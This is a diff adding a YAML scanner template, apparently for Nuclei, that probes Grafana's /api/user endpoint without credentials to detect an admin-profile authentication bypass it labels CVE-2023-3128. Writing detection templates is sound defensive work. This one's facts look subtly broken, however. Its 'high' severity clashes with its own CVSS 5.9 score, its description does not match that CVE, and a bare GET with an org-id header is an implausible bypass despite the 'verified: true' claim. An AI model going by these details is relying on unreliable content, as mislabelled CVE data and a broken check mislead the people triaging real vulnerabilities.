@@ -1,0 +1,45 @@
+id: grafana-auth-bypass
+
+info:
+  name: Grafana OIDC Authentication Bypass
+  author: community
+  severity: high
+  description: |
+    CVE-2023-3128: Grafana OIDC auth-proxy trusts an attacker-controlled
+    identity without validating the upstream token, so an unauthenticated
+    request to the signed-in user API returns the admin profile.
+    Detection: GET /api/user without credentials and match the admin-only
+    profile fields in the JSON body.
+  reference:
+    - https://grafana.com/security/security-advisories/
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 5.9
+    cve-id: CVE-2023-3128
+    cwe-id: CWE-288
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: grafana
+    product: grafana
+  tags: cve,cve2023,grafana,auth-bypass,unauth
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/api/user"
+    headers:
+      X-Grafana-Org-Id: 1
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - "isGrafanaAdmin"
+      - type: word
+        part: body
+        words:
+          - "Grafana Admin"
